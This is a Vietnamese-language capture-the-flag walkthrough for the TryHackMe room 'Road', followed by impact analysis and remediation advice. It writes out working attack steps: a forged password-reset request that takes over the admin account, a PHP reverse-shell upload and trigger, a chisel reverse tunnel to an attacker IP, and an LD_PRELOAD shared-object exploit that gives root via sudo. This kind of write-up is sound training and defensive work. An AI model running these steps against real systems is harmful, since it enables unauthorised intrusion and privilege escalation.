@@ -1,0 +1,211 @@
+---
+title: 'Road'
+description: 'Một form upload ẩn và một chức năng reset mật khẩu hỏng cho phép user thường chiếm tài khoản admin; PHP shell, MongoDB nội bộ không xác thực, và cấu hình sudo LD_PRELOAD nối chuỗi lên root.'
+date: 2026-07-29
+platform: tryhackme
+room: 'Road'
+roomUrl: 'https://tryhackme.com/room/road'
+difficulty: medium
+tags:
+  - 'web'
+  - 'file-upload'
+  - 'idor'
+  - 'php'
+  - 'rce'
+  - 'port-forwarding'
+  - 'sudo'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'insecure direct object reference'
+  - 'cleartext database credentials'
+  - 'insecure sudo configuration'
+  - 'wildcard injection'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Road — Reset Mật Khẩu Hỏng Chiếm Admin, Một PHP Shell, Loot Mongo, Và LD_PRELOAD Lên Root**
+
+_Một walkthrough cho phòng boot2root "Road" trên TryHackMe. Một form upload ẩn và một endpoint reset mật khẩu tin tưởng vào username do client gửi lên cho phép bất kỳ user nào đã đăng ký reset mật khẩu của admin và chiếm tài khoản. Từ đó, một chỗ upload avatar không lọc cho ta PHP web shell; một MongoDB nội bộ không xác thực làm lộ một mật khẩu dùng lại; và một binary backup được phép chạy qua sudo nhưng giữ lại_ _`LD_PRELOAD`_ _cho ta root._
+
+> Flag, mật khẩu crack/loot được, và IP máy tấn công đều được che. Road là phòng luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu huấn luyện được phép. Giá trị flag hiển thị dưới dạng `<redacted>`; nửa plaintext của bất kỳ credential nào đều được giữ kín.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+`gobuster` tìm ra `/v2/` → đăng ký một tài khoản và đăng nhập → trang profile làm lộ `admin@sky.thm` và đường dẫn upload avatar `/v2/profileimages/` → chức năng **ResetUser** tin tưởng vào **`username`** **do client kiểm soát** (thấy trong Burp), nên ta reset mật khẩu của **admin** và đăng nhập bằng admin → upload một **PHP reverse shell** làm avatar admin (không lọc) → shell `www-data`, lấy **user.txt** → `linpeas` + `chisel` lộ ra một **MongoDB nội bộ không xác thực** (27017) mà DB `backup` chứa `webdeveloper:<redacted>` → `su webdeveloper` → `sudo -l` cho phép `/usr/bin/sky_backup_utility`, một wrapper `tar *`; `secure_path` chặn chiêu wildcard, nhưng `env_keep+=LD_PRELOAD` thì không → **LD_PRELOAD** một `.so` độc hại → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu
+80/tcp open  http    Apache 2.4.41 (Ubuntu)
+```
+
+Dò thư mục web root làm hiện ra các đường dẫn đáng chú ý:
+
+```text
+gobuster dir -u http://$IP/ -w /usr/share/wordlists/dirb/big.txt -t 120 -x php,txt,html
+# assets/      (301)
+# phpMyAdmin/  (301)
+# career.html  (200)
+# index.html   (200)
+# v2/          (301)   <- ứng dụng thực sự
+```
+
+Trên `/career.html`, danh sách "current openings" trông như bị cắt; HTML có một khối bị ẩn bằng `display:none`. Đổi thành `display:block` làm lộ một form upload ẩn — gợi ý rằng upload là quan trọng ở đây, dù portal thực sự nằm dưới `/v2/`.
+
+### **Bước 1 — Đăng ký, rồi chiếm admin qua reset mật khẩu hỏng**
+
+`/v2/admin/login.html` có nút **Register**, nên ta tạo một tài khoản thường và đăng nhập. Bên trong, hầu hết nút đều vô dụng, nhưng một vài cái hoạt động:
+
+- **Profile** cho thấy chỗ upload avatar và một ghi chú đáng chú ý: _"only admin has access to this feature. Please drop an email to_ _`admin@sky.thm`\*\*"_ — đồng thời làm lộ thư mục avatar `/v2/profileimages/`.
+- **Users → ResetUser** cho ta reset một mật khẩu, nhưng trường **Username** bị làm mờ (cố định là user của chính ta).
+
+Cái làm mờ đó chỉ là phía client. Bắt request `POST` reset trong Burp cho thấy **username được gửi trong body** và hoàn toàn sửa được:
+
+```text
+POST /v2/.../reset ...
+username=admin&password=NewPass123!     # đổi username của chính ta -> admin
+```
+
+<Callout type="insight">
+
+Endpoint reset phân quyền theo **username mà client gửi lên**, chứ không theo phiên đăng nhập — một **IDOR / broken access control** kinh điển. Một trường form bị disable không phải là biện pháp bảo mật; server phải ràng buộc việc reset vào user đã xác thực.
+
+</Callout>
+
+Ta đặt `username=admin`, gửi, đăng xuất, rồi đăng nhập lại bằng **admin** với mật khẩu ta chọn.
+
+### **Bước 2 — Upload avatar admin → PHP web shell (user flag)**
+
+Với quyền admin, chỗ upload avatar profile nhận một **file PHP** mà không lọc gì. Ta upload một PHP reverse shell và kích hoạt nó từ đường dẫn đã biết:
+
+```text
+# upload revshell.php qua Profile -> avatar, rồi:
+curl http://$IP/v2/profileimages/revshell.php
+```
+
+Bắt shell với quyền `www-data` và đọc user flag:
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x -> uid=33(www-data)
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+cat /home/webdeveloper/user.txt
+# <redacted>
+```
+
+### **Bước 3 — MongoDB nội bộ làm lộ một mật khẩu dùng lại**
+
+`linpeas` cho thấy nhiều dịch vụ chỉ lắng nghe trên loopback:
+
+```text
+127.0.0.1:9000   127.0.0.1:27017   127.0.0.1:33060   127.0.0.1:3306
+```
+
+Cổng 27017 là MongoDB. Ta pivot vào bằng `chisel` (reverse SOCKS) — hoặc đơn giản dùng luôn client `mongo` có sẵn trên máy — và thấy database **không có kiểm soát truy cập**:
+
+```text
+# máy tấn công:
+chisel server -p 8888 --reverse
+# mục tiêu:
+./chisel client $ATTACKER_IP:8888 R:socks
+
+# trên máy mục tiêu:
+mongo --port 27017
+> show dbs           # admin, backup, config, local
+> use backup
+> db.user.find()
+# ... { "Name" : "webdeveloper", "Pass" : "<redacted>" } ...
+```
+
+Database `backup` lưu mật khẩu của `webdeveloper` dạng cleartext. Nó được dùng lại cho tài khoản local:
+
+```text
+su webdeveloper     # mật khẩu: <redacted>
+```
+
+### **Bước 4 — Leo thang đặc quyền: sudo + LD_PRELOAD**
+
+`webdeveloper` được chạy một binary bằng root mà không cần mật khẩu:
+
+```text
+sudo -l
+# env_keep+=LD_PRELOAD
+# (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility
+```
+
+`strings` cho thấy tiện ích này shell out sang `tar` với một **wildcard**:
+
+```text
+tar -czvf /root/.backup/sky-backup.tar.gz /var/www/html/*
+```
+
+Chiêu wildcard `tar` kinh điển (thả các file `--checkpoint=1 --checkpoint-action=exec=...` vào `/var/www/html`) **thất bại ở đây** vì sudo đã đặt `secure_path`, nên `tar` được resolve từ một PATH tin cậy. Nhưng dòng sudoers giữ lại `LD_PRELOAD` — một đường thắng đơn giản hơn nhiều.
+
+<Callout type="insight">
+
+`env_keep+=LD_PRELOAD` nghĩa là biến môi trường này sống sót vào chương trình chạy bằng root. Ta preload một shared object nhỏ mà constructor của nó thả một root shell — không cần hiểu binary kia làm gì cả.
+
+</Callout>
+
+```text
+cat > /tmp/exploit.c <<'EOF'
+#include <stdlib.h>
+#include <unistd.h>
+void _init() { unsetenv("LD_PRELOAD"); setgid(0); setuid(0); system("/bin/bash"); }
+EOF
+gcc -fPIC -shared -nostartfiles -o /tmp/exploit.so /tmp/exploit.c
+
+sudo LD_PRELOAD=/tmp/exploit.so /usr/bin/sky_backup_utility
+# root@road:~# id -> uid=0(root)
+cat /root/root.txt
+# <redacted>
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Nghiêm trọng — từ không xác thực lên root (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* Một tài khoản tự đăng ký là đủ để đạt full root:
+
+- **Broken access control** trong reset mật khẩu = **chiếm tài khoản admin** tức thì bởi bất kỳ user đã đăng ký nào.
+- **Upload file không giới hạn** trên avatar admin = **thực thi mã từ xa** với quyền `www-data`.
+- Một **MongoDB nội bộ không xác thực** lưu một **mật khẩu cleartext dùng lại**, bắc cầu từ user web sang user shell.
+- Một **luật sudo giữ lại** **`LD_PRELOAD`** biến một binary được phép duy nhất thành **thực thi mã tùy ý với quyền root**.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Phân quyền phía server.** Ràng buộc reset mật khẩu vào phiên đã xác thực; đừng bao giờ tin `username` do client gửi, và đừng dựa vào một trường form bị disable.
+2. **Kiểm tra upload.** Giới hạn upload avatar vào đúng kiểu ảnh, lưu ngoài web root (hoặc tắt thực thi), và randomize tên file.
+3. **Xác thực MongoDB.** Bật auth và bind vào loopback với credential thực; đừng lưu mật khẩu cleartext, và đừng dùng lại chúng cho tài khoản OS.
+4. **Siết sudo.** Bỏ `env_keep+=LD_PRELOAD`, tránh `tar` wildcard trong script đặc quyền, và cấp lệnh hẹp nhất có thể.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Disabled ≠ enforced.** Một trường bị làm mờ chỉ là UI, không phải phân quyền. Server phải kiểm tra lại ai được reset cho ai.
+- **Upload + đường dẫn biết trước = RCE.** Việc lộ `/v2/profileimages/` biến một upload không lọc thành một shell chỉ một dòng.
+- **Dịch vụ nội bộ vẫn trong phạm vi.** `linpeas` + `chisel` làm lộ một database không xác thực đã trao cho ta một mật khẩu dùng lại.
+- **`LD_PRELOAD`** **trong sudoers là một món quà.** Khi chiêu wildcard bị `secure_path` chặn, các biến môi trường được giữ lại là thứ tiếp theo cần kiểm tra.
+
+Cảm ơn bạn đã đọc. Road là một chuỗi gọn gàng, mỗi mắt xích yếu — reset tin client, upload không lọc, database mở, sudo lỏng — đều có thể vá độc lập, nhưng gộp lại chúng đưa một khách truy cập ẩn danh đi thẳng tới root.
